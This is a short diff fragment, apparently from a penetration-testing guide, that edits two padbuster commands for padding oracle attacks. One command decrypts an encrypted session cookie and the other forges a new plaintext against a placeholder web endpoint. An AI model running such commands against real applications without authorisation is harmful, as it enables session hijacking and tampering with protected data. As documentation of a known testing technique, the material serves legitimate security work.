@@ -29,13 +29,13 @@ Use padbuster for automated exploitation against web applications:
 ```bash
 # Decrypt an encrypted cookie value
 # URL is the endpoint, EncryptedValue is the target, BlockSize is typically 8 or 16
-padbuster http://target.com/app?token=<REDACTED> EncryptedValue 16 \
+padbuster http://target.com/app?token=EncryptedValue EncryptedValue 16 \
   -cookies "session=EncryptedValue" \
   -encoding 0 \
   -error "invalid"
 
 # Forge a new plaintext value using the discovered oracle
-padbuster http://target.com/app?token=<REDACTED> EncryptedValue 16 \
+padbuster http://target.com/app?token=EncryptedValue EncryptedValue 16 \
   -cookies "session=EncryptedValue" \
   -encoding 0 \
   -error "invalid" \
